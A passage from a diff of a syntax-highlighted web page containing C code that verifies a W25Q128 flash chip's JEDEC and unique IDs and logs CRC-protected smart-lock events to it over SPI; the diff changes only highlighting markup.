-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="kt">uint8_t</span> <span class="n">method</span><span class="p">;</span>       <span class="c1">// Numeric code for unlock method
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="kt">uint8_t</span> <span class="n">status</span><span class="p">;</span>       <span class="c1">// Numeric code for status (success, failure)
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="p">}</span> <span class="n">SmartLockEvent</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl">    <span class="kt">uint8_t</span> <span class="n">eventType</span><span class="p">;</span>    <span class="c1">// Numeric code for type of event // 0 to 255 (0xFF)
+</span></span></span><span class="line"><span class="cl">    <span class="kt">uint16_t</span> <span class="n">userId</span><span class="p">;</span>      <span class="c1">// Numeric user identifier // 0 t0 65535 (0xFFFF)
+</span></span></span><span class="line"><span class="cl">    <span class="kt">uint8_t</span> <span class="n">method</span><span class="p">;</span>       <span class="c1">// Numeric code for unlock method
+</span></span></span><span class="line"><span class="cl">    <span class="kt">uint8_t</span> <span class="n">status</span><span class="p">;</span>       <span class="c1">// Numeric code for status (success, failure)
+</span></span></span><span class="line"><span class="cl"><span class="p">}</span> <span class="n">SmartLockEvent</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="c1">// Function Prototypes
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="kt">int</span> <span class="nf">log_event</span><span class="p">(</span><span class="k">const</span> <span class="n">SmartLockEvent</span> <span class="n">event</span><span class="p">,</span> <span class="kt">uint32_t</span> <span class="n">sector</span><span class="p">,</span> <span class="kt">uint32_t</span> <span class="n">address</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl"><span class="kt">int</span> <span class="nf">log_event</span><span class="p">(</span><span class="k">const</span> <span class="n">SmartLockEvent</span> <span class="n">event</span><span class="p">,</span> <span class="kt">uint32_t</span> <span class="n">sector</span><span class="p">,</span> <span class="kt">uint32_t</span> <span class="n">address</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl"><span class="kt">uint32_t</span> <span class="nf">calculateCRC32</span><span class="p">(</span><span class="k">const</span> <span class="kt">uint8_t</span> <span class="o">*</span><span class="n">data</span><span class="p">,</span> <span class="kt">size_t</span> <span class="n">length</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl"><span class="kt">void</span> <span class="nf">write_to_flash</span><span class="p">(</span><span class="kt">uint32_t</span> <span class="n">sector</span><span class="p">,</span> <span class="kt">uint32_t</span> <span class="n">address</span><span class="p">,</span> <span class="kt">uint8_t</span> <span class="o">*</span><span class="n">data</span><span class="p">,</span> <span class="kt">size_t</span> <span class="n">length</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="c1">// CRC-32 calculation function
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="kt">uint32_t</span> <span class="nf">calculateCRC32</span><span class="p">(</span><span class="k">const</span> <span class="kt">uint8_t</span> <span class="o">*</span><span class="n">data</span><span class="p">,</span> <span class="kt">size_t</span> <span class="n">length</span><span class="p">)</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl"><span class="kt">uint32_t</span> <span class="nf">calculateCRC32</span><span class="p">(</span><span class="k">const</span> <span class="kt">uint8_t</span> <span class="o">*</span><span class="n">data</span><span class="p">,</span> <span class="kt">size_t</span> <span class="n">length</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">    <span class="kt">uint32_t</span> <span class="n">crc</span> <span class="o">=</span> <span class="mh">0xFFFFFFFF</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">    <span class="k">for</span> <span class="p">(</span><span class="kt">size_t</span> <span class="n">i</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span> <span class="n">i</span> <span class="o">&lt;</span> <span class="n">length</span><span class="p">;</span> <span class="o">++</span><span class="n">i</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">        <span class="n">crc</span> <span class="o">^=</span> <span class="n">data</span><span class="p">[</span><span class="n">i</span><span class="p">];</span>
@@ -1462,40 +1462,40 @@ NOTE: Network is regtest, check connection info in the handler first.</div>
 </span></span><span class="line"><span class="cl">    <span class="kt">uint16_t</span> <span class="n">n</span><span class="p">;</span>    
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="kt">bool</span> <span class="n">jedecid_match</span> <span class="o">=</span> <span class="nb">true</span><span class="p">;</span> <span class="c1">// Assume true, prove false
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="kt">bool</span> <span class="n">uid_match</span> <span class="o">=</span> <span class="nb">true</span><span class="p">;</span> <span class="c1">// Assume true, prove false
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>          
+</span></span></span><span class="line"><span class="cl">    <span class="kt">bool</span> <span class="n">uid_match</span> <span class="o">=</span> <span class="nb">true</span><span class="p">;</span> <span class="c1">// Assume true, prove false
+</span></span></span><span class="line"><span class="cl">          
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// JEDEC ID to verify against 
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="kt">uint8_t</span> <span class="n">expectedJedec</span><span class="p">[</span><span class="mi">3</span><span class="p">]</span> <span class="o">=</span> <span class="p">{</span><span class="mh">0xEF</span><span class="p">,</span> <span class="mh">0x40</span><span class="p">,</span> <span class="mh">0x18</span><span class="p">};</span>
+</span></span></span><span class="line"><span class="cl">    <span class="kt">uint8_t</span> <span class="n">expectedJedec</span><span class="p">[</span><span class="mi">3</span><span class="p">]</span> <span class="o">=</span> <span class="p">{</span><span class="mh">0xEF</span><span class="p">,</span> <span class="mh">0x40</span><span class="p">,</span> <span class="mh">0x18</span><span class="p">};</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// UID to verify against 
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="kt">uint8_t</span> <span class="n">expectedUID</span><span class="p">[</span><span class="mi">8</span><span class="p">]</span> <span class="o">=</span> <span class="p">{</span><span class="mh">0xd2</span><span class="p">,</span> <span class="mh">0x66</span><span class="p">,</span> <span class="mh">0xb4</span><span class="p">,</span> <span class="mh">0x21</span><span class="p">,</span> <span class="mh">0x83</span><span class="p">,</span> <span class="mh">0x1f</span><span class="p">,</span> <span class="mh">0x09</span><span class="p">,</span> <span class="mh">0x2b</span><span class="p">};</span>
+</span></span></span><span class="line"><span class="cl">    <span class="kt">uint8_t</span> <span class="n">expectedUID</span><span class="p">[</span><span class="mi">8</span><span class="p">]</span> <span class="o">=</span> <span class="p">{</span><span class="mh">0xd2</span><span class="p">,</span> <span class="mh">0x66</span><span class="p">,</span> <span class="mh">0xb4</span><span class="p">,</span> <span class="mh">0x21</span><span class="p">,</span> <span class="mh">0x83</span><span class="p">,</span> <span class="mh">0x1f</span><span class="p">,</span> <span class="mh">0x09</span><span class="p">,</span> <span class="mh">0x2b</span><span class="p">};</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// SPI channel 0 at 2MHz.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="c1">// Start SPI channel 0 with 2MHz
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="k">if</span> <span class="p">(</span><span class="nf">wiringPiSPISetup</span><span class="p">(</span><span class="n">SPI_CHANNEL</span><span class="p">,</span> <span class="mi">2000000</span><span class="p">)</span> <span class="o">&lt;</span> <span class="mi">0</span><span class="p">)</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl">    <span class="c1">// Start SPI channel 0 with 2MHz
+</span></span></span><span class="line"><span class="cl">    <span class="k">if</span> <span class="p">(</span><span class="nf">wiringPiSPISetup</span><span class="p">(</span><span class="n">SPI_CHANNEL</span><span class="p">,</span> <span class="mi">2000000</span><span class="p">)</span> <span class="o">&lt;</span> <span class="mi">0</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">      <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;SPISetup failed:</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="p">}</span>
 </span></span><span class="line"><span class="cl">    
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Start Flash Memory
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">W25Q128_begin</span><span class="p">(</span><span class="n">SPI_CHANNEL</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">    <span class="nf">W25Q128_begin</span><span class="p">(</span><span class="n">SPI_CHANNEL</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    
 </span></span><span class="line"><span class="cl">    <span class="c1">// JEDEC ID Get
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="c1">//W25Q128_readManufacturer(buf);
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">W25Q128_readManufacturer</span><span class="p">(</span><span class="n">jedc</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">    <span class="c1">//W25Q128_readManufacturer(buf);
+</span></span></span><span class="line"><span class="cl">    <span class="nf">W25Q128_readManufacturer</span><span class="p">(</span><span class="n">jedc</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;JEDEC ID : &#34;</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="k">for</span> <span class="p">(</span><span class="n">i</span><span class="o">=</span><span class="mi">0</span><span class="p">;</span> <span class="n">i</span><span class="o">&lt;</span> <span class="mi">3</span><span class="p">;</span> <span class="n">i</span><span class="o">++</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">      <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;%x &#34;</span><span class="p">,</span><span class="n">jedc</span><span class="p">[</span><span class="n">i</span><span class="p">]);</span>
 </span></span><span class="line"><span class="cl">    <span class="p">}</span>
 </span></span><span class="line"><span class="cl">    
 </span></span><span class="line"><span class="cl">    <span class="c1">// Iterate over the array and compare elements
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="k">for</span> <span class="p">(</span><span class="kt">int</span> <span class="n">i</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span> <span class="n">i</span> <span class="o">&lt;</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">jedc</span><span class="p">)</span><span class="o">/</span><span class="k">sizeof</span><span class="p">(</span><span class="n">jedc</span><span class="p">[</span><span class="mi">0</span><span class="p">]);</span> <span class="o">++</span><span class="n">i</span><span class="p">)</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl">    <span class="k">for</span> <span class="p">(</span><span class="kt">int</span> <span class="n">i</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span> <span class="n">i</span> <span class="o">&lt;</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">jedc</span><span class="p">)</span><span class="o">/</span><span class="k">sizeof</span><span class="p">(</span><span class="n">jedc</span><span class="p">[</span><span class="mi">0</span><span class="p">]);</span> <span class="o">++</span><span class="n">i</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">        <span class="k">if</span> <span class="p">(</span><span class="n">jedc</span><span class="p">[</span><span class="n">i</span><span class="p">]</span> <span class="o">!=</span> <span class="n">expectedJedec</span><span class="p">[</span><span class="n">i</span><span class="p">])</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">            <span class="n">jedecid_match</span> <span class="o">=</span> <span class="nb">false</span><span class="p">;</span> <span class="c1">// Set match to false if any element doesn&#39;t match
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>            <span class="k">break</span><span class="p">;</span> <span class="c1">// No need to check further if a mismatch is found
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>        <span class="p">}</span>
+</span></span></span><span class="line"><span class="cl">            <span class="k">break</span><span class="p">;</span> <span class="c1">// No need to check further if a mismatch is found
+</span></span></span><span class="line"><span class="cl">        <span class="p">}</span>
 </span></span><span class="line"><span class="cl">    <span class="p">}</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="k">if</span> <span class="p">(</span><span class="n">jedecid_match</span><span class="p">)</span> <span class="p">{</span>
@@ -1506,8 +1506,8 @@ NOTE: Network is regtest, check connection info in the handler first.</div>
 </span></span><span class="line"><span class="cl">    <span class="p">}</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Unique ID
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="c1">// Unique ID Get
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">W25Q128_readUniqieID</span><span class="p">(</span><span class="n">uid</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">    <span class="c1">// Unique ID Get
+</span></span></span><span class="line"><span class="cl">    <span class="nf">W25Q128_readUniqieID</span><span class="p">(</span><span class="n">uid</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;Unique ID : &#34;</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="k">for</span> <span class="p">(</span><span class="n">i</span><span class="o">=</span><span class="mi">0</span><span class="p">;</span> <span class="n">i</span><span class="o">&lt;</span> <span class="mi">8</span><span class="p">;</span> <span class="n">i</span><span class="o">++</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">      <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;%x &#34;</span><span class="p">,</span><span class="n">uid</span><span class="p">[</span><span class="n">i</span><span class="p">]);</span>
@@ -1515,11 +1515,11 @@ NOTE: Network is regtest, check connection info in the handler first.</div>
 </span></span><span class="line"><span class="cl">    <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">  
 </span></span><span class="line"><span class="cl">    <span class="c1">// Iterate over the array and compare elements
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="k">for</span> <span class="p">(</span><span class="kt">int</span> <span class="n">i</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span> <span class="n">i</span> <span class="o">&lt;</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">uid</span><span class="p">)</span><span class="o">/</span><span class="k">sizeof</span><span class="p">(</span><span class="n">uid</span><span class="p">[</span><span class="mi">0</span><span class="p">]);</span> <span class="o">++</span><span class="n">i</span><span class="p">)</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl">    <span class="k">for</span> <span class="p">(</span><span class="kt">int</span> <span class="n">i</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span> <span class="n">i</span> <span class="o">&lt;</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">uid</span><span class="p">)</span><span class="o">/</span><span class="k">sizeof</span><span class="p">(</span><span class="n">uid</span><span class="p">[</span><span class="mi">0</span><span class="p">]);</span> <span class="o">++</span><span class="n">i</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">        <span class="k">if</span> <span class="p">(</span><span class="n">uid</span><span class="p">[</span><span class="n">i</span><span class="p">]</span> <span class="o">!=</span> <span class="n">expectedUID</span><span class="p">[</span><span class="n">i</span><span class="p">])</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">            <span class="n">uid_match</span> <span class="o">=</span> <span class="nb">false</span><span class="p">;</span> <span class="c1">// Set match to false if any element doesn&#39;t match
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>            <span class="k">break</span><span class="p">;</span> <span class="c1">// No need to check further if a mismatch is found
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>        <span class="p">}</span>
+</span></span></span><span class="line"><span class="cl">            <span class="k">break</span><span class="p">;</span> <span class="c1">// No need to check further if a mismatch is found
+</span></span></span><span class="line"><span class="cl">        <span class="p">}</span>
 </span></span><span class="line"><span class="cl">    <span class="p">}</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="k">if</span> <span class="p">(</span><span class="n">uid_match</span><span class="p">)</span> <span class="p">{</span>
@@ -1532,7 +1532,7 @@ NOTE: Network is regtest, check connection info in the handler first.</div>
 </span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="mi">1</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl"><span class="p">}</span>
 </span></span><span class="line"><span class="cl"><span class="c1">// Implementations
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="kt">int</span> <span class="nf">log_event</span><span class="p">(</span><span class="k">const</span> <span class="n">SmartLockEvent</span> <span class="n">event</span><span class="p">,</span> <span class="kt">uint32_t</span> <span class="n">sector</span><span class="p">,</span> <span class="kt">uint32_t</span> <span class="n">address</span><span class="p">)</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl"><span class="kt">int</span> <span class="nf">log_event</span><span class="p">(</span><span class="k">const</span> <span class="n">SmartLockEvent</span> <span class="n">event</span><span class="p">,</span> <span class="kt">uint32_t</span> <span class="n">sector</span><span class="p">,</span> <span class="kt">uint32_t</span> <span class="n">address</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="kt">bool</span> <span class="n">memory_verified</span> <span class="o">=</span> <span class="nb">false</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">    <span class="kt">uint8_t</span> <span class="n">i</span><span class="p">;</span>
@@ -1544,11 +1544,11 @@ NOTE: Network is regtest, check connection info in the handler first.</div>
 </span></span><span class="line"><span class="cl">    <span class="k">if</span> <span class="p">(</span><span class="o">!</span><span class="n">memory_verified</span><span class="p">)</span> <span class="k">return</span> <span class="mi">0</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">     <span class="c1">// Start Flash Memory
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">W25Q128_begin</span><span class="p">(</span><span class="n">SPI_CHANNEL</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">    <span class="nf">W25Q128_begin</span><span class="p">(</span><span class="n">SPI_CHANNEL</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Erase data by Sector
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="k">if</span> <span class="p">(</span><span class="n">address</span> <span class="o">==</span> <span class="mi">0</span><span class="p">){</span>
+</span></span></span><span class="line"><span class="cl">    <span class="k">if</span> <span class="p">(</span><span class="n">address</span> <span class="o">==</span> <span class="mi">0</span><span class="p">){</span>
 </span></span><span class="line"><span class="cl">        <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;ERASE SECTOR!&#34;</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">        <span class="n">n</span> <span class="o">=</span> <span class="nf">W25Q128_eraseSector</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span> <span class="nb">true</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">        <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;Erase Sector(0): n=%d</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">,</span><span class="n">n</span><span class="p">);</span>
@@ -1558,22 +1558,22 @@ NOTE: Network is regtest, check connection info in the handler first.</div>
 </span></span><span class="line"><span class="cl">    <span class="p">}</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="kt">uint8_t</span> <span class="n">buffer</span><span class="p">[</span><span class="k">sizeof</span><span class="p">(</span><span class="n">SmartLockEvent</span><span class="p">)</span> <span class="o">+</span> <span class="k">sizeof</span><span class="p">(</span><span class="kt">uint32_t</span><span class="p">)];</span> <span class="c1">// Buffer for event and CRC
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="kt">uint32_t</span> <span class="n">crc</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl">    <span class="kt">uint32_t</span> <span class="n">crc</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="nf">memset</span><span class="p">(</span><span class="n">buffer</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">SmartLockEvent</span><span class="p">)</span> <span class="o">+</span> <span class="k">sizeof</span><span class="p">(</span><span class="kt">uint32_t</span><span class="p">));</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Serialize the event
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">memcpy</span><span class="p">(</span><span class="n">buffer</span><span class="p">,</span> <span class="o">&amp;</span><span class="n">event</span><span class="p">,</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">SmartLockEvent</span><span class="p">));</span>
+</span></span></span><span class="line"><span class="cl">    <span class="nf">memcpy</span><span class="p">(</span><span class="n">buffer</span><span class="p">,</span> <span class="o">&amp;</span><span class="n">event</span><span class="p">,</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">SmartLockEvent</span><span class="p">));</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Calculate CRC for the serialized event
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="n">crc</span> <span class="o">=</span> <span class="nf">calculateCRC32</span><span class="p">(</span><span class="n">buffer</span><span class="p">,</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">SmartLockEvent</span><span class="p">));</span>
+</span></span></span><span class="line"><span class="cl">    <span class="n">crc</span> <span class="o">=</span> <span class="nf">calculateCRC32</span><span class="p">(</span><span class="n">buffer</span><span class="p">,</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">SmartLockEvent</span><span class="p">));</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Append CRC to the buffer
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">memcpy</span><span class="p">(</span><span class="n">buffer</span> <span class="o">+</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">SmartLockEvent</span><span class="p">),</span> <span class="o">&amp;</span><span class="n">crc</span><span class="p">,</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">crc</span><span class="p">));</span>
+</span></span></span><span class="line"><span class="cl">    <span class="nf">memcpy</span><span class="p">(</span><span class="n">buffer</span> <span class="o">+</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">SmartLockEvent</span><span class="p">),</span> <span class="o">&amp;</span><span class="n">crc</span><span class="p">,</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">crc</span><span class="p">));</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Print the SmartLockEvent for debugging
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;SmartLockEvent:</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">    <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;SmartLockEvent:</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;Timestamp: %u</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">,</span> <span class="n">event</span><span class="p">.</span><span class="n">timestamp</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;EventType: %u</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">,</span> <span class="n">event</span><span class="p">.</span><span class="n">eventType</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;UserId: %u</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">,</span> <span class="n">event</span><span class="p">.</span><span class="n">userId</span><span class="p">);</span>
@@ -1581,20 +1581,20 @@ NOTE: Network is regtest, check connection info in the handler first.</div>
 </span></span><span class="line"><span class="cl">    <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;Status: %u</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">,</span> <span class="n">event</span><span class="p">.</span><span class="n">status</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Print the serialized buffer (including CRC) for debugging
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;Serialized Buffer (including CRC):&#34;</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">    <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;Serialized Buffer (including CRC):&#34;</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="k">for</span> <span class="p">(</span><span class="kt">size_t</span> <span class="n">i</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span> <span class="n">i</span> <span class="o">&lt;</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">buffer</span><span class="p">);</span> <span class="o">++</span><span class="n">i</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">        <span class="k">if</span> <span class="p">(</span><span class="n">i</span> <span class="o">%</span> <span class="mi">16</span> <span class="o">==</span> <span class="mi">0</span><span class="p">)</span> <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">);</span> <span class="c1">// New line for readability every 16 bytes
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>        <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;%02X &#34;</span><span class="p">,</span> <span class="n">buffer</span><span class="p">[</span><span class="n">i</span><span class="p">]);</span>
+</span></span></span><span class="line"><span class="cl">        <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;%02X &#34;</span><span class="p">,</span> <span class="n">buffer</span><span class="p">[</span><span class="n">i</span><span class="p">]);</span>
 </span></span><span class="line"><span class="cl">    <span class="p">}</span>
 </span></span><span class="line"><span class="cl">    <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Write the buffer to flash
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">write_to_flash</span><span class="p">(</span><span class="n">sector</span><span class="p">,</span> <span class="n">address</span><span class="p">,</span> <span class="n">buffer</span><span class="p">,</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">buffer</span><span class="p">));</span>
+</span></span></span><span class="line"><span class="cl">    <span class="nf">write_to_flash</span><span class="p">(</span><span class="n">sector</span><span class="p">,</span> <span class="n">address</span><span class="p">,</span> <span class="n">buffer</span><span class="p">,</span> <span class="k">sizeof</span><span class="p">(</span><span class="n">buffer</span><span class="p">));</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Read 256 byte data from Address=0
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">memset</span><span class="p">(</span><span class="n">buf</span><span class="p">,</span><span class="mi">0</span><span class="p">,</span><span class="mi">256</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">    <span class="nf">memset</span><span class="p">(</span><span class="n">buf</span><span class="p">,</span><span class="mi">0</span><span class="p">,</span><span class="mi">256</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="n">n</span> <span class="o">=</span>  <span class="nf">W25Q128_read</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span> <span class="n">buf</span><span class="p">,</span> <span class="mi">256</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;Read Data: n=%d</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">,</span><span class="n">n</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="nf">dump</span><span class="p">(</span><span class="n">buf</span><span class="p">,</span><span class="mi">256</span><span class="p">);</span>
@@ -1604,11 +1604,11 @@ NOTE: Network is regtest, check connection info in the handler first.</div>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="c1">// encrypts log events 
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="kt">void</span> <span class="nf">encrypt_data</span><span class="p">(</span><span class="kt">uint8_t</span> <span class="o">*</span><span class="n">data</span><span class="p">,</span> <span class="kt">size_t</span> <span class="n">data_length</span><span class="p">,</span> <span class="kt">uint8_t</span> <span class="n">register_number</span><span class="p">,</span> <span class="kt">uint32_t</span> <span class="n">address</span><span class="p">)</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl"><span class="kt">void</span> <span class="nf">encrypt_data</span><span class="p">(</span><span class="kt">uint8_t</span> <span class="o">*</span><span class="n">data</span><span class="p">,</span> <span class="kt">size_t</span> <span class="n">data_length</span><span class="p">,</span> <span class="kt">uint8_t</span> <span class="n">register_number</span><span class="p">,</span> <span class="kt">uint32_t</span> <span class="n">address</span><span class="p">)</span> <span class="p">{</span>
